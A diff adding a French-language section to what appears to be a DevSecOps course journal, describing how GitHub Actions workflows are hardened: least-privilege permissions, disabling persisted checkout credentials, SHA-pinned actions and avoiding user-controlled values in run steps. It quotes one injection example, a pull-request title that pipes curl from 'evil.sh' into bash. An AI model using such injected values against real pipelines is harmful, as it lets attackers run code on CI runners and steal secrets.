@@ -476,4 +476,49 @@ L'idée : bloquer les secrets **à deux endroits**. Sur le poste du développeur
 | GitHub (serveur) | Push protection | au push | difficile (il faut justifier le contournement dans GitHub) |
 | Pipeline | job `secrets` (gitleaks-action) | à chaque PR / push, et à la demande sur tout l'historique | non : la CI est obligatoire pour fusionner (si on l'ajoute aux checks requis) |
 
+**Étape 5 – Durcir les workflows**
+
+L'idée : un workflow est du code qui tourne avec des droits sur le dépôt (jeton `GITHUB_TOKEN`, secrets de production). S'il est compromis (action tierce piratée, injection), l'attaquant récupère ces droits. On réduit donc **ce qu'il peut faire** et **ce qu'on exécute sans le savoir**. Appliqué aux **4 workflows** : `ci.yml`, `cd.yml`, `rollback.yml`, `security.yml`.
+
+1. O **`permissions: {}` au niveau du workflow, puis les droits job par job** (R7, moindre privilège). Par défaut, un job n'a donc **aucun** droit ; chacun déclare seulement ce qu'il utilise :
+
+   | Workflow | Job | Droits |
+   | --- | --- | --- |
+   | `ci.yml` | `lint`, `test` | `contents: read` |
+   | `cd.yml` | `image` | `contents: read`, `packages: write` (pousser l'image) |
+   | `cd.yml` | `deploy-recette`, `deploy-production` | `contents: read`, `packages: read` |
+   | `cd.yml` | `release` | `contents: write` (seul job qui écrit : créer la release) |
+   | `rollback.yml` | `rollback` | `contents: read`, `packages: read` |
+   | `security.yml` | `secrets` | `contents: read`, `pull-requests: read` |
+
+   Avant, `ci.yml` donnait `contents: read` à tout le workflow, et `cd.yml` / `rollback.yml` n'avaient rien au niveau du workflow : un job ajouté plus tard sans `permissions:` aurait reçu les droits par défaut du dépôt.
+
+2. O **`persist-credentials: false` sur tous les `actions/checkout`**. Par défaut, checkout **laisse le jeton GitHub dans `.git/config`** pour permettre des `git push`. N'importe quelle étape suivante (une dépendance pip, une action tierce) pourrait le lire. Aucun de nos jobs ne pousse avec `git` (la release utilise `gh` avec `GH_TOKEN`), donc on désactive partout.
+
+3. O **Actions épinglées par SHA de commit complet**, version en commentaire. Un tag (`@v4`) est une étiquette **déplaçable** : si le dépôt de l'action est piraté, l'attaquant déplace `v4` vers du code malveillant et tous les pipelines l'exécutent au prochain run (c'est arrivé en mars 2025 avec `tj-actions/changed-files`, qui a affiché les secrets de milliers de dépôts dans les logs). Un SHA désigne **un contenu précis**, il ne peut pas être changé (même logique que le digest d'image du Jour 2).
+
+   J'ai épinglé **toutes** les actions (pas seulement les 2 demandées), en gardant la même version majeure :
+
+   | Action | Version | SHA |
+   | --- | --- | --- |
+   | `actions/checkout` | v4.4.0 | `11d5960a326750d5838078e36cf38b85af677262` |
+   | `actions/setup-python` | v5.6.0 | `a26af69be951a213d495a4c3e4e4022e16d87065` |
+   | `actions/upload-artifact` | v4.6.2 | `ea165f8d65b6e75b540449e92b4886f43607fa02` |
+   | `docker/setup-buildx-action` | v3.12.0 | `8d2750c68a42422c14e847fe6c8ac0403b4cbd6f` |
+   | `docker/login-action` | v3.7.0 | `c94ce9fb468520275223c153574b00df6fe4bcc9` |
+   | `docker/metadata-action` | v5.10.0 | `c299e40c65443455700f0fdfc63efafe5b349051` |
+   | `docker/build-push-action` | v6.19.2 | `10e90e3645eae34f1e60eeb005ba3a3d33f178e8` |
+   | `gitleaks/gitleaks-action` | v2.3.9 | `ff98106e4c7b2bc287b24eaf42907196329070c7` |
+
+   - Exemple : `uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262 # v4.4.0`
+   - SHA trouvés avec `gh api repos/<action>/commits/<tag>`. Vérification : c'est le même SHA que GitHub affichait déjà pour `actions/checkout@v4` dans les logs du job gitleaks.
+   - Contrepartie : un SHA ne se met pas à jour tout seul. C'est Dependabot (étape 6, écosystème `github-actions`) qui proposera les nouvelles versions par PR, avec le SHA et le commentaire mis à jour.
+
+4. O **Aucune commande `run:` n'utilise `${{ github.event... }}`** (vérifié avec `grep`). Ces valeurs (titre de PR, nom de branche, message de commit) sont **écrites par l'utilisateur** : collées dans un script, une PR intitulée `"; curl evil.sh | bash; "` exécuterait la commande sur le runner.
+   - Par précaution, j'ai aussi sorti des `run:` les `${{ needs.image.outputs.* }}` de `cd.yml` : ils passent maintenant par `env:` (`IMAGE`, `VERSION`) et le script lit `"$IMAGE"`. La valeur est alors traitée comme du **texte**, jamais comme du code shell. C'était déjà le cas dans `rollback.yml` (saisie `version`).
+
+5. O **Vérifications** : YAML valide pour les 4 fichiers, et `actionlint` (outil d'analyse des workflows GitHub, lancé en Docker) ne trouve **aucune erreur**.
+
+<!-- TODO après la PR : CI + Security verts sur la PR, puis run CD complet (recette + production) vert après fusion -->
+
 ## Jour 4 – DAST, non-régression, performance du pipeline
